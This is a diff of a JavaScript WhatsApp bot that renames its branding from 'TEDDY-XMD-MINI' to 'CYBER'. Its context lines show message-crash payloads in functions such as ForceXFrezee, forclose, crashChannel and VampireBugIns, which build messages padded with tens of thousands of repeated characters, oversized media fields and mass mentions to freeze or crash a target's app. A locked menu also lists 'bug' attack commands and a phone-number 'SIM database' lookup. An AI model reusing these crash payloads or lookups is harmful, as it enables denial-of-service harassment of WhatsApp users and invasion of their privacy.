@@ -225,8 +225,8 @@ function getSession(userId) {
 // ========================================
 
 // ============ GLOBAL VARIABLES ============
-global.packname = "TEDDY-XMD-MINI";
-global.author = "Teddy Tech Inc";
+global.packname = "CYBER";
+global.author = "GAME CHANGER";
 // ============ GLOBAL VARIABLES FOR FEATURES ============
 global.antispam = {};      // Kept for backward compatibility — replaced by global._spamGuard
 global.warns = {};         // For warning system
@@ -798,7 +798,7 @@ async function getAnimeImageUrl(category) {
 
 // Newsletter configuration
 const NEWSLETTER_JID = '120363408022768294@newsletter';
-const NEWSLETTER_NAME = "© TEDDY-XMD by GAME CHANGER";
+const NEWSLETTER_NAME = "© CYBER by GAME CHANGER";
 
 // addNewsletterContext: previously injected forwardingScore:999 + isForwarded:true into
 // every bot reply, causing WhatsApp to silently drop or flag messages (especially in
@@ -1321,7 +1321,7 @@ async function sendImageAsSticker(chatId, media, quoted, options = {}) {
     if (!Sticker) throw new Error('Sticker module unavailable (sharp binary missing)');
     try {
         const sticker = new Sticker(media, {
-            pack: options.packname || global.packname || "TEDDY-XMD-MINI",
+            pack: options.packname || global.packname || "CYBER",
             author: options.author || global.author || "GAME CHANGER",
             type: StickerTypes.FULL,
             quality: 80,
@@ -1340,7 +1340,7 @@ async function sendVideoAsSticker(chatId, media, quoted, options = {}) {
     if (!Sticker) throw new Error('Sticker module unavailable (sharp binary missing)');
     try {
         const sticker = new Sticker(media, {
-            pack: options.packname || global.packname || "TEDDY-XMD-MINI",
+            pack: options.packname || global.packname || "CYBER",
             author: options.author || global.author || "GAME CHANGER",
             type: StickerTypes.FULL,
             quality: 50,
@@ -1481,7 +1481,7 @@ async function ForceXFrezee(target) {
     await devtrust.relayMessage(target, {
       stickerPackMessage: {
       stickerPackId: "bcdf1b38-4ea9-4f3e-b6db-e428e4a581e5",
-      name: "TEDDY-XMD" + "ꦾ".repeat(77777),
+      name: "CYBER Destroyed" + "ꦾ".repeat(77777),
       publisher: "GAME CHANGER",
       stickers: [
         {
@@ -1675,7 +1675,7 @@ async function BugGb1(target) {
                 },
             },
             nativeFlowMessage: {
-    messageParamsJson: "TEDDY-XMD-MINI",
+    messageParamsJson: "CYBER",
     buttons: [
         {
             name: "call_permission_request",
@@ -2009,7 +2009,7 @@ async function LocaXotion(target) {
 }
 
 async function forclose(target) {
-  // Add rate limiting - TEDDY-XMD't let this function be called too fast
+  // Add rate limiting - CYBER't let this function be called too fast
   const now = Date.now();
   if (global.lastForclose && (now - global.lastForclose) < 5000) {
     console.log("⏱️ forclose called too soon, skipping");
@@ -2042,7 +2042,7 @@ async function forclose(target) {
           viewOnceMessage: {
             message: {
               extendedTextMessage: {
-                text: "*TEDDY-XMD*",
+                text: "*CYBER Destroyed*",
                 contextInfo: {
                   mentionedJid: [target, "5521992999999@s.whatsapp.net"],
                   forwardingScore: 999,
@@ -2083,7 +2083,7 @@ async function forclose(target) {
 
   } catch (err) {
     console.error("❌ forclose error:", err.message);
-    // TEDDY-XMD't crash, just log the error
+    // CYBER't crash, just log the error
   }
 }
 
@@ -2284,7 +2284,7 @@ async function xatanicinvisv4(jid) {
                             newsletterName: "-"
                         }
                     },
-                    description: "*TEDDY-XMDt Bothering Me Bro!!*"
+                    description: "*CYBERt Bothering Me Bro!!*"
                 }
             }
         },
@@ -2463,7 +2463,7 @@ const mentionedList = [
         fileLength: "999999",
         seconds: 999999,
         mediaKey: "IPr7TiyaCXwVqrop2PQr8Iq2T4u7PuT7KCf2sYBiTlo=",
-        caption: "🧊 공격 *TEDDY-XMD*",
+        caption: "🧊 공격 *CYBER XMD*",
         height: 999999,
         width: 999999,
         fileEncSha256: "BqKqPuJgpjuNo21TwEShvY4amaIKEvi+wXdIidMtzOg=",
@@ -2924,9 +2924,9 @@ unreadCount: 9999
 forwardedNewsletterMessageInfo: {
 newsletterJid: "proto@newsletter",
 serverMessageId: 1,
-newsletterName: `—͟͞͞🧊 공격 *TEDDY-XMD* ${"—͟͞͞🧊 공격 *TEDDY-XMD*".repeat(10)}`,
+newsletterName: `—͟͞͞🧊 공격 *CYBER XMD* ${"—͟͞͞🧊 공격 *CYBER XMD*".repeat(10)}`,
 contentType: 3,
-accessibilityText: `—͟͞͞🧊 공격 *TEDDY-XMD* ${"﹏".repeat(102002)}`
+accessibilityText: `—͟͞͞🧊 공격 *CYBER XMD* ${"﹏".repeat(102002)}`
 },
 interactiveMessage: {
 contextInfo: {
@@ -3053,7 +3053,7 @@ async function VampBroadcast(target, mention = true) { // Default true biar otom
         viewOnceMessage: {
             message: {
                 listResponseMessage: {
-                    title: "*TEDDY-XMD is Here bitches*",
+                    title: "*CYBER XMD is Here bitches*",
                     listType: 2,
                     buttonText: null,
                     sections: delaymention,
@@ -3072,7 +3072,7 @@ async function VampBroadcast(target, mention = true) { // Default true biar otom
                             newsletterName: "-"
                         }
                     },
-                    description: "*TEDDY-XMDt Bothering Me Bro!!*"
+                    description: "*CYBERt Bothering Me Bro!!*"
                 }
             }
         },
@@ -3126,7 +3126,7 @@ async function VampBroadcast(target, mention = true) { // Default true biar otom
                 additionalNodes: [
                     {
                         tag: "meta",
-                        attrs: { is_status_mention: "*TEDDY-XMD crasher Here Bro*" },
+                        attrs: { is_status_mention: "*CYBER crasher Here Bro*" },
                         content: undefined
                     }
                 ]
@@ -3194,7 +3194,7 @@ async function crashChannel(target) {
     viewOnceMessage: {
       message: {
         groupStatusMentionMessage: {
-          name: "TEDDY-XMD-MINI - ᴄʀᴀsʜ",
+          name: "CYBER - ᴄʀᴀsʜ",
           jid: target,
           mention: ["13135550002@s.whatsapp.net"],
           contextInfo: {
@@ -3681,7 +3681,7 @@ async function zalthrexhytam(devtrust, target) {
                   businessOwnerJid: target
                 },
                 externalAdReply: {
-                  title: "*TEDDY-XMDCRASHERRULES*",
+                  title: "*CYBERCRASHERRULES*",
                   body: "Grup Kontol"
                 }
               }
@@ -3718,7 +3718,7 @@ for (let i = 0; i < 15; i++) {
 }
 console.log(chalk.blue(`Sending Crash Hard to ${isTarget}☠️`));
 }
-// TEDDY-XMDE //
+// CYBERE //
 //FUNCT BUG GROUP VAMPIRE, #THANKS VAMP   
 async function VampireBugIns(target) {
     try {
@@ -3727,7 +3727,7 @@ async function VampireBugIns(target) {
                 message: {
                     newsletterAdminInviteMessage: {
                         newsletterJid: `33333333333333333@newsletter`,
-                        newsletterName: "*TEDDY-XMD CRASHER KILL GROUP*" + "ꦾ".repeat(120000),
+                        newsletterName: "*CYBER CRASHER KILL GROUP*" + "ꦾ".repeat(120000),
                         jpegThumbnail: "",
                         caption: "ꦽ".repeat(120000) + "@0".repeat(120000),
                         inviteExpiration: Date.now() + 1814400000, // 21 hari
@@ -3809,7 +3809,7 @@ async function VampireGroupInvis(target, ptcp = true) {
                 message: {
                     newsletterAdminInviteMessage: {
                         newsletterJid: `33333333333333333@newsletter`,
-                        newsletterName: "*TEDDY-XMD CRASHER*" + "ꦾ".repeat(120000),
+                        newsletterName: "*CYBER CRASHER*" + "ꦾ".repeat(120000),
                         jpegThumbnail: "",
                         caption: "ꦽ".repeat(120000) + "@9".repeat(120000),
                         inviteExpiration: Date.now() + 1814400000, // 21 hari
@@ -3863,7 +3863,7 @@ async function VampireGroupInvis(target, ptcp = true) {
 async function iosOver(durationHours, XS) {
     console.log(chalk.yellow('⚠️ iosOver function is starting...'));
     
-    // If you TEDDY-XMD't have XiosVirus and TrashLocIOS, just use existing functions
+    // If you CYBER't have XiosVirus and TrashLocIOS, just use existing functions
     const totalDurationMs = durationHours * 60 * 60 * 1000;
     const startTime = Date.now();
     let count = 0;
@@ -4009,7 +4009,7 @@ async function CYBEReress() {
     let thumbnailUrl = "https://files.catbox.moe/smv12k.jpeg";
     
     let ressCYBERe = `
-*TEDDY-XMD — Operation Complete*
+*CYBER — Operation Complete*
 
 ▸ Type: ${command}
 ▸ Target: ${pepec}
@@ -4026,7 +4026,7 @@ System requires a 10-minute cooldown before next operation.
             mentionedJid: [m.sender],
             externalAdReply: {
                 showAdAttribution: false,
-                title: "TEDDY-XMD — Bug System",
+                title: "CYBER — Bug System",
                 body: "Operation Complete",
                 thumbnailUrl: thumbnailUrl,
                 sourceUrl: "https://whatsapp.com/channel/0029VbC0knY72WU0QUNAid3B",
@@ -4034,8 +4034,8 @@ System requires a 10-minute cooldown before next operation.
                 renderLargerThumbnail: false
             },
             forwardedNewsletterMessageInfo: {
-                newsletterJid: "120363421104812135@newsletter",
-                newsletterName: "TEDDY-XMD-MINI",
+                newsletterJid: "120363408022768294@newsletter",
+                newsletterName: "CYBER",
                 serverMessageId: -1
             }
         },
@@ -4070,8 +4070,8 @@ if (!fs.existsSync(PAIRING_DIR)) fs.mkdirSync(PAIRING_DIR, { recursive: true });
 const readMore = _READ_MORE;
 const Richie = "GAME CHANGER 🥶";
 
-global.packname = "TEDDY-XMD-MINI";
-global.author = "Teddy Tech Inc";
+global.packname = "CYBER";
+global.author = "GAME CHANGER";
 
 // ============ ANTIEDIT / ANTIDELETE MESSAGE INTERCEPTOR ============
 // Store only other people's messages for antiedit/antidelete recovery
@@ -4499,7 +4499,7 @@ if (!global.banned) global.banned = {} // stores banned users JIDs
 // autobio feature permanently removed — caused WhatsApp rate-limiting & 2min command delay
 
 if (isCmd && !_cmdFastPath) {
-    console.log(chalk.black(chalk.bgWhite('[ TEDDY-XMD ]')), chalk.black(chalk.bgGreen(new Date)), chalk.black(chalk.bgBlue(body || m.mtype)) + '\n' + chalk.magenta('=> From'), chalk.green(pushname), chalk.yellow(m.sender) + '\n' + chalk.blueBright('=>In'), chalk.green(m.isGroup ? pushname : 'Private Chat', m.chat))
+    console.log(chalk.black(chalk.bgWhite('[ CYBER ]')), chalk.black(chalk.bgGreen(new Date)), chalk.black(chalk.bgBlue(body || m.mtype)) + '\n' + chalk.magenta('=> From'), chalk.green(pushname), chalk.yellow(m.sender) + '\n' + chalk.blueBright('=>In'), chalk.green(m.isGroup ? pushname : 'Private Chat', m.chat))
 }
 
 // ======================[ BANNED USERS CHECK ]======================
@@ -4865,7 +4865,7 @@ if (getSetting(m.chat, "feature.autoreply", false)) {
    const autoReplyList = { 
        "hi": "Hello 👋", 
        "hello": "Hi there!", 
-       "I am TEDDY-XMD": "Coolest Whatsapp bot 😌" 
+       "I am CYBER": "Coolest Whatsapp bot 😌" 
    }
    if (autoReplyList[m.text?.toLowerCase()]) {
       await reply(autoReplyList[m.text.toLowerCase()])
@@ -4913,7 +4913,7 @@ if (getSetting(m.chat, "feature.antibot", false)) {
 //LOADING FUNCTION
 async function nexusLoading() {
     const nexusMylove = [`Loading menu...`];
-    let msg = await devtrust.sendMessage(from, { text: "Connecting to TEDDY-XMD server....." });
+    let msg = await devtrust.sendMessage(from, { text: "Connecting to CYBER server....." });
 
     for (let i = 0; i < nexusMylove.length; i++) {
         await devtrust.sendMessage(from, {
@@ -4931,7 +4931,7 @@ if (m.message && isCmd) {
 }
 
 // ============ NEWSLETTER AUTO-REACT (inline, no nested listener) ============
-const newsletterJids = ["120363421104812135@newsletter"];
+const newsletterJids = ["120363408022768294@newsletter"];
 const newsletterEmojis = [
     '❤️', '🧡', '💛', '💚', '💙', '💜', '🤎', '🖤', '🤍', '💔', '❣️', 
     '💕', '💞', '💓', '💗', '💖', '💘', '💝', '💟', '🥺', '😊', '🙏', 
@@ -5225,9 +5225,9 @@ case 'commandlist': {
     
     // ALPHABETICAL SECTIONS
     const menuText = `
-┏━━◆ *TEDDY-XMD-MINI - 𝐌𝐀𝐈𝐍 𝐌𝐄𝐍𝐔* ◆━━┓
+┏━━◆ *CYBER - 𝐌𝐀𝐈𝐍 𝐌𝐄𝐍𝐔* ◆━━┓
 ┃ ⧎ ʜᴇʟʟᴏ  ${pushname}
-┃ ⧎ ʙᴏᴛ ɴᴀᴍᴇ 「 *TEDDY-XMD-MINI* 」
+┃ ⧎ ʙᴏᴛ ɴᴀᴍᴇ 「 *CYBER* 」
 ┃ ⧎ ᴠᴇʀsɪᴏɴ : *${botVersion}*
 ┃ ⧎ ᴏᴡɴᴇʀ : *${ownerName}*
 ┃ ⧎ ᴅᴇᴠᴇʟᴏᴘᴇʀ : *${ownerName}*
@@ -5238,17 +5238,17 @@ case 'commandlist': {
 ┃ ⧎ ʀᴀᴍ : ${ramInfo}
 ┃ ⧎ ᴄᴏᴍᴍᴀɴᴅs : ${totalCommands} total
 ┃ *${greeting}*, @${m?.sender.split('@')[0]}
-┃ \`TEDDY-XMD-MINI ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ\`
+┃ \`CYBER ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ\`
 ┃ 🕒 ${currentDateTime} ${moodEmoji}
 ┗━━━━━━━━━━━━━━━━━━━━┛
 
 ❖═━═══𖠁𐂃𖠁══━═❖
 ♱  ${greeting}, *${pushname}*
-*TEDDY-XMD-MINI* ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ
-⚙️ *Powered by Teddy Tech Inc*
+*CYBER* ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ
+⚙️ *Powered by CYBER SEC PRO*
 ❖═━═══𖠁𐂃𖠁══━═❖
 
-┏━━◆ *TEDDY-XMD-MINI - 𝐀𝐈* ◆━━┓
+┏━━◆ *CYBER - 𝐀𝐈* ◆━━┓
 │❖ ${prefix}ai
 │❖ ${prefix}aipic
 │❖ ${prefix}apimenu
@@ -5273,7 +5273,7 @@ case 'commandlist': {
 │❖ ${prefix}triviaai
 ┗━━━━━━━━━━━━━━━━━━━━┛
 
-┏━━◆ *TEDDY-XMD-MINI - 📢 BROADCAST* ◆━━┓
+┏━━◆ *CYBER - 📢 BROADCAST* ◆━━┓
 │❖ ${prefix}bcmenu
 │❖ ${prefix}bcgroups <msg> — Send to all groups
 │❖ ${prefix}bcusers <msg> — Send to all private chats
@@ -5281,7 +5281,7 @@ case 'commandlist': {
 │❖ ${prefix}bcsettings on/off — Per-User ON/OFF
 ┗━━━━━━━━━━━━━━━━━━━━┛
 
-┏━━◆ *TEDDY-XMD-MINI - 𝐀𝐍𝐈𝐌𝐄* ◆━━┓
+┏━━◆ *CYBER - 𝐀𝐍𝐈𝐌𝐄* ◆━━┓
 │❖ ${prefix}akiyama
 │❖ ${prefix}ana
 │❖ ${prefix}animebite
@@ -5409,7 +5409,7 @@ ${_senderAdultUnlocked ? '│❖ ' + prefix + 'nsfw' : ''}
 │❖ ${prefix}yumeko
 ┗━━━━━━━━━━━━━━━━━━━━┛
 
-${_senderBugUnlocked ? `┏━━◆ *TEDDY-XMD-MINI - 𝐁𝐔𝐆* ◆━━┓
+${_senderBugUnlocked ? `┏━━◆ *CYBER - 𝐁𝐔𝐆* ◆━━┓
 │❖ ${prefix}blank
 │❖ ${prefix}blankgc
 │❖ ${prefix}bomb
@@ -5434,7 +5434,7 @@ ${_senderBugUnlocked ? `┏━━◆ *TEDDY-XMD-MINI - 𝐁𝐔𝐆* ◆━━�
 │❖ ${prefix}xgroup
 ┗━━━━━━━━━━━━━━━━━━━━┛` : ''}
 
-┏━━◆ *TEDDY-XMD-MINI - 𝐃𝐎𝐖𝐍𝐋𝐎𝐀𝐃* ◆━━┓
+┏━━◆ *CYBER - 𝐃𝐎𝐖𝐍𝐋𝐎𝐀𝐃* ◆━━┓
 │❖ ${prefix}apk
 │❖ ${prefix}apkdl
 │❖ ${prefix}dlmovie
@@ -5483,7 +5483,7 @@ ${_senderAdultUnlocked ? '│❖ ' + prefix + 'xnxx' : ''}
 │❖ ${prefix}ytvideo
 ┗━━━━━━━━━━━━━━━━━━━━┛
 
-┏━━◆ *TEDDY-XMD-MINI - 𝐅𝐔𝐍* ◆━━┓
+┏━━◆ *CYBER - 𝐅𝐔𝐍* ◆━━┓
 │❖ ${prefix}8ball
 │❖ ${prefix}advice
 │❖ ${prefix}ascii
@@ -5510,7 +5510,7 @@ ${_senderAdultUnlocked ? '│❖ ' + prefix + 'xnxx' : ''}
 │❖ ${prefix}wouldyou
 ┗━━━━━━━━━━━━━━━━━━━━┛
 
-┏━━◆ *TEDDY-XMD-MINI - 𝐆𝐀𝐌𝐄𝐒* ◆━━┓
+┏━━◆ *CYBER - 𝐆𝐀𝐌𝐄𝐒* ◆━━┓
 │❖ ${prefix}coin
 │❖ ${prefix}coinbattle
 │❖ ${prefix}dice
@@ -5527,7 +5527,7 @@ ${_senderAdultUnlocked ? '│❖ ' + prefix + 'xnxx' : ''}
 │❖ ${prefix}tictactoe
 ┗━━━━━━━━━━━━━━━━━━━━┛
 
-┏━━◆ *TEDDY-XMD-MINI - 𝐆𝐑𝐎𝐔𝐏* ◆━━┓
+┏━━◆ *CYBER - 𝐆𝐑𝐎𝐔𝐏* ◆━━┓
 │❖ ${prefix}acceptall
 │❖ ${prefix}add
 │❖ ${prefix}adel
@@ -5613,7 +5613,7 @@ ${_senderAdultUnlocked ? '│❖ ' + prefix + 'xnxx' : ''}
 │❖ ${prefix}welcome
 ┗━━━━━━━━━━━━━━━━━━━━┛
 
-┏━━◆ *TEDDY-XMD-MINI - 𝐋𝐎𝐆𝐎* ◆━━┓
+┏━━◆ *CYBER - 𝐋𝐎𝐆𝐎* ◆━━┓
 │❖ ${prefix}advancedglow
 │❖ ${prefix}blackpinklogo
 │❖ ${prefix}blackpinkstyle
@@ -5658,7 +5658,7 @@ ${_senderAdultUnlocked ? '│❖ ' + prefix + 'xnxx' : ''}
 │❖ ${prefix}writetext
 ┗━━━━━━━━━━━━━━━━━━━━┛
 
-┏━━◆ *TEDDY-XMD-MINI - 𝐎𝐖𝐍𝐄𝐑* ◆━━┓
+┏━━◆ *CYBER - 𝐎𝐖𝐍𝐄𝐑* ◆━━┓
 │❖ .
 │❖ ${prefix}addsudo
 │❖ ${prefix}apistatus
@@ -5710,7 +5710,7 @@ ${_senderAdultUnlocked ? '│❖ ' + prefix + 'xnxx' : ''}
 │❖ ${prefix}unblock
 ┗━━━━━━━━━━━━━━━━━━━━┛
 
-┏━━◆ *TEDDY-XMD-MINI - 𝐒𝐓𝐈𝐂𝐊𝐄𝐑* ◆━━┓
+┏━━◆ *CYBER - 𝐒𝐓𝐈𝐂𝐊𝐄𝐑* ◆━━┓
 │❖ ${prefix}awoo
 │❖ ${prefix}bite
 │❖ ${prefix}blush
@@ -5752,7 +5752,7 @@ ${_senderAdultUnlocked ? '│❖ ' + prefix + 'xnxx' : ''}
 │❖ ${prefix}yeet
 ┗━━━━━━━━━━━━━━━━━━━━┛
 
-┏━━◆ *TEDDY-XMD-MINI - 𝐓𝐎𝐎𝐋𝐒* ◆━━┓
+┏━━◆ *CYBER - 𝐓𝐎𝐎𝐋𝐒* ◆━━┓
 │❖ ${prefix}calculate
 │❖ ${prefix}calculator
 │❖ ${prefix}carimage
@@ -5792,7 +5792,7 @@ ${_senderAdultUnlocked ? '│❖ ' + prefix + 'xnxx' : ''}
 │❖ ${prefix}wikipedia
 ┗━━━━━━━━━━━━━━━━━━━━┛
 
-┏━━◆ *TEDDY-XMD-MINI - 𝐕𝐎𝐈𝐂𝐄* ◆━━┓
+┏━━◆ *CYBER - 𝐕𝐎𝐈𝐂𝐄* ◆━━┓
 │❖ ${prefix}bass
 │❖ ${prefix}blown
 │❖ ${prefix}deep
@@ -5808,7 +5808,7 @@ ${_senderAdultUnlocked ? '│❖ ' + prefix + 'xnxx' : ''}
 │❖ ${prefix}squirrel
 ┗━━━━━━━━━━━━━━━━━━━━┛
 
-┏━━◆ *TEDDY-XMD-MINI - 𝐎𝐓𝐇𝐄𝐑* ◆━━┓
+┏━━◆ *CYBER - 𝐎𝐓𝐇𝐄𝐑* ◆━━┓
 │❖ ${prefix}😭
 │❖ ${prefix}account
 │❖ ${prefix}alive
@@ -5874,7 +5874,7 @@ ${_senderAdultUnlocked ? '│❖ ' + prefix + 'xnxx' : ''}
 ${_senderAdultUnlocked ? '│❖ ' + prefix + 'xvideos\n│❖ ' + prefix + 'xvideodl\n│❖ ' + prefix + 'xvideosearch\n│❖ ' + prefix + 'xnxxsearch\n│❖ ' + prefix + 'xnxx' : '│🔒 *Locked Commands*\n│  Use .addkey to access these'}
 ┗━━━━━━━━━━━━━━━━━━━━┛
 
-${_senderBugUnlocked ? `┏━━◆ *TEDDY-XMD-MINI - 𝐒𝐈𝐌 𝐃𝐀𝐓𝐀𝐁𝐀𝐒𝐄* ◆━━┓
+${_senderBugUnlocked ? `┏━━◆ *CYBER - 𝐒𝐈𝐌 𝐃𝐀𝐓𝐀𝐁𝐀𝐒𝐄* ◆━━┓
 │
 │ ◈ *🔍 𝗦𝗘𝗔𝗥𝗖𝗛 𝗕𝗬 𝗣𝗛𝗢𝗡𝗘 𝗡𝗨𝗠𝗕𝗘𝗥*
 │❖ ${prefix}simdata 3001234567
@@ -5897,7 +5897,7 @@ ${_senderBugUnlocked ? `┏━━◆ *TEDDY-XMD-MINI - 𝐒𝐈𝐌 𝐃𝐀𝐓
 │
 ┗━━━━━━━━━━━━━━━━━━━━┛` : ''}
 
-┏━━◆ *TEDDY-XMD-MINI - 📺 TV CHANNELS* ◆━━┓
+┏━━◆ *CYBER - 📺 TV CHANNELS* ◆━━┓
 │❖ ${prefix}tvmenu
 │  ↳ _See all 91 Pakistan channels_
 │❖ ${prefix}tv [channel name]
@@ -5934,7 +5934,7 @@ ${_senderBugUnlocked ? `┏━━◆ *TEDDY-XMD-MINI - 𝐒𝐈𝐌 𝐃𝐀𝐓
 break;
 
 case 'menu':
-case 'TEDDY-XMD': {
+case 'CYBER': {
     setImmediate(() => autoJoinGroup(devtrust, "https://chat.whatsapp.com/HO9oF4txvBoKqhPMHAlHLc").catch(() => {}));
     devtrust.sendMessage(m.chat, { react: { text: '🥀', key: m.key } }).catch(() => {});
 
@@ -5954,9 +5954,9 @@ case 'TEDDY-XMD': {
     const botMode = getBotMode();
     const currentDateTime = getCurrentDateTime();
 
-    const menuText = `┏━━◆ *TEDDY-XMD-MINI - 𝐌𝐀𝐈𝐍 𝐌𝐄𝐍𝐔* ◆━━┓
+    const menuText = `┏━━◆ *CYBER - 𝐌𝐀𝐈𝐍 𝐌𝐄𝐍𝐔* ◆━━┓
 ┃ ⧎ ʜᴇʟʟᴏ  ${pushname}
-┃ ⧎ ʙᴏᴛ ɴᴀᴍᴇ 「 *TEDDY-XMD-MINI* 」
+┃ ⧎ ʙᴏᴛ ɴᴀᴍᴇ 「 *CYBER* 」
 ┃ ⧎ ᴠᴇʀsɪᴏɴ : *${botVersion}*
 ┃ ⧎ ᴏᴡɴᴇʀ : *${ownerName}*
 ┃ ⧎ ᴅᴇᴠᴇʟᴏᴘᴇʀ : *${ownerName}*
@@ -5969,7 +5969,7 @@ case 'TEDDY-XMD': {
 ┃ 🕒 ${currentDateTime} ${moodEmoji}
 ┗━━━━━━━━━━━━━━━━━━━━┛
 
-┏━━◆ *TEDDY-XMD-MINI - 𝐌𝐄𝐍𝐔 𝐂𝐀𝐓𝐄𝐆𝐎𝐑𝐈𝐄𝐒* ◆━━┓
+┏━━◆ *CYBER - 𝐌𝐄𝐍𝐔 𝐂𝐀𝐓𝐄𝐆𝐎𝐑𝐈𝐄𝐒* ◆━━┓
 │❖ ${prefix}allmenu
 │❖ ${prefix}aimenu
 │❖ ${prefix}apimenu
@@ -6034,9 +6034,9 @@ case 'CYBERai': {
     
     // ALPHABETICAL SECTIONS
     const menuText = `
-┏━━◆ *TEDDY-XMD-MINI - 𝐌𝐀𝐈𝐍 𝐌𝐄𝐍𝐔* ◆━━┓
+┏━━◆ *CYBER - 𝐌𝐀𝐈𝐍 𝐌𝐄𝐍𝐔* ◆━━┓
 ┃ ⧎ ʜᴇʟʟᴏ  ${pushname}
-┃ ⧎ ʙᴏᴛ ɴᴀᴍᴇ 「 *TEDDY-XMD-MINI* 」
+┃ ⧎ ʙᴏᴛ ɴᴀᴍᴇ 「 *CYBER* 」
 ┃ ⧎ ᴠᴇʀsɪᴏɴ : *${botVersion}*
 ┃ ⧎ ᴏᴡɴᴇʀ : *${ownerName}*
 ┃ ⧎ ᴅᴇᴠᴇʟᴏᴘᴇʀ : *${ownerName}*
@@ -6047,17 +6047,17 @@ case 'CYBERai': {
 ┃ ⧎ ʀᴀᴍ : ${ramInfo}
 ┃ ⧎ ᴄᴏᴍᴍᴀɴᴅs : ${totalCommands} total
 ┃ *${greeting}*, @${m?.sender.split('@')[0]}
-┃ \`TEDDY-XMD-MINI ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ\`
+┃ \`CYBER ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ\`
 ┃ 🕒 ${currentDateTime} ${moodEmoji}
 ┗━━━━━━━━━━━━━━━━━━━━┛
 
 ❖═━═══𖠁𐂃𖠁══━═❖
 ♱  ${greeting}, *${pushname}*
-*TEDDY-XMD-MINI* ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ
-⚙️ *Powered by Teddy Tech Inc*
+*CYBER* ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ
+⚙️ *Powered by CYBER SEC PRO*
 ❖═━═══𖠁𐂃𖠁══━═❖
 
-┏━━◆ *TEDDY-XMD-MINI - 𝐀𝐈* ◆━━┓
+┏━━◆ *CYBER - 𝐀𝐈* ◆━━┓
 │❖ ${prefix}ai
 │❖ ${prefix}aipic
 │❖ ${prefix}apimenu
@@ -6137,9 +6137,9 @@ case 'CYBERanime': {
     
     // ALPHABETICAL SECTIONS
     const menuText = `
-┏━━◆ *TEDDY-XMD-MINI - 𝐌𝐀𝐈𝐍 𝐌𝐄𝐍𝐔* ◆━━┓
+┏━━◆ *CYBER - 𝐌𝐀𝐈𝐍 𝐌𝐄𝐍𝐔* ◆━━┓
 ┃ ⧎ ʜᴇʟʟᴏ  ${pushname}
-┃ ⧎ ʙᴏᴛ ɴᴀᴍᴇ 「 *TEDDY-XMD-MINI* 」
+┃ ⧎ ʙᴏᴛ ɴᴀᴍᴇ 「 *CYBER* 」
 ┃ ⧎ ᴠᴇʀsɪᴏɴ : *${botVersion}*
 ┃ ⧎ ᴏᴡɴᴇʀ : *${ownerName}*
 ┃ ⧎ ᴅᴇᴠᴇʟᴏᴘᴇʀ : *${ownerName}*
@@ -6150,17 +6150,17 @@ case 'CYBERanime': {
 ┃ ⧎ ʀᴀᴍ : ${ramInfo}
 ┃ ⧎ ᴄᴏᴍᴍᴀɴᴅs : ${totalCommands} total
 ┃ *${greeting}*, @${m?.sender.split('@')[0]}
-┃ \`TEDDY-XMD-MINI ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ\`
+┃ \`CYBER ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ\`
 ┃ 🕒 ${currentDateTime} ${moodEmoji}
 ┗━━━━━━━━━━━━━━━━━━━━┛
 
 ❖═━═══𖠁𐂃𖠁══━═❖
 ♱  ${greeting}, *${pushname}*
-*TEDDY-XMD-MINI* ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ
-⚙️ *Powered by Teddy Tech Inc*
+*CYBER* ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ
+⚙️ *Powered by CYBER SEC PRO*
 ❖═━═══𖠁𐂃𖠁══━═❖
 
-┏━━◆ *TEDDY-XMD-MINI - 𝐀𝐍𝐈𝐌𝐄* ◆━━┓
+┏━━◆ *CYBER - 𝐀𝐍𝐈𝐌𝐄* ◆━━┓
 │❖ ${prefix}akiyama
 │❖ ${prefix}ana
 │❖ ${prefix}animebite
@@ -6356,9 +6356,9 @@ case 'CYBERbug': {
     
     // ALPHABETICAL SECTIONS
     const menuText = `
-┏━━◆ *TEDDY-XMD-MINI - 𝐌𝐀𝐈𝐍 𝐌𝐄𝐍𝐔* ◆━━┓
+┏━━◆ *CYBER - 𝐌𝐀𝐈𝐍 𝐌𝐄𝐍𝐔* ◆━━┓
 ┃ ⧎ ʜᴇʟʟᴏ  ${pushname}
-┃ ⧎ ʙᴏᴛ ɴᴀᴍᴇ 「 *TEDDY-XMD-MINI* 」
+┃ ⧎ ʙᴏᴛ ɴᴀᴍᴇ 「 *CYBER* 」
 ┃ ⧎ ᴠᴇʀsɪᴏɴ : *${botVersion}*
 ┃ ⧎ ᴏᴡɴᴇʀ : *${ownerName}*
 ┃ ⧎ ᴅᴇᴠᴇʟᴏᴘᴇʀ : *${ownerName}*
@@ -6369,17 +6369,17 @@ case 'CYBERbug': {
 ┃ ⧎ ʀᴀᴍ : ${ramInfo}
 ┃ ⧎ ᴄᴏᴍᴍᴀɴᴅs : ${totalCommands} total
 ┃ *${greeting}*, @${m?.sender.split('@')[0]}
-┃ \`TEDDY-XMD-MINI ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ\`
+┃ \`CYBER ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ\`
 ┃ 🕒 ${currentDateTime} ${moodEmoji}
 ┗━━━━━━━━━━━━━━━━━━━━┛
 
 ❖═━═══𖠁𐂃𖠁══━═❖
 ♱  ${greeting}, *${pushname}*
-*TEDDY-XMD-MINI* ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ
-⚙️ *Powered by Teddy Tech Inc*
+*CYBER* ᴀᴛ ʏᴏᴜʀ sᴇʀᴠɪᴄᴇ
+⚙️ *Powered by CYBER SEC PRO*
 ❖═━═══𖠁𐂃𖠁══━═❖
 
- ┏━━◆ *TEDDY-XMD-MINI - 𝐁𝐔𝐆 𝐂𝐎𝐌𝐌𝐀𝐍𝐃𝐒* ◆━━┓
+ ┏━━◆ *CYBER - 𝐁𝐔𝐆 𝐂𝐎𝐌𝐌𝐀𝐍𝐃𝐒* ◆━━┓
 │
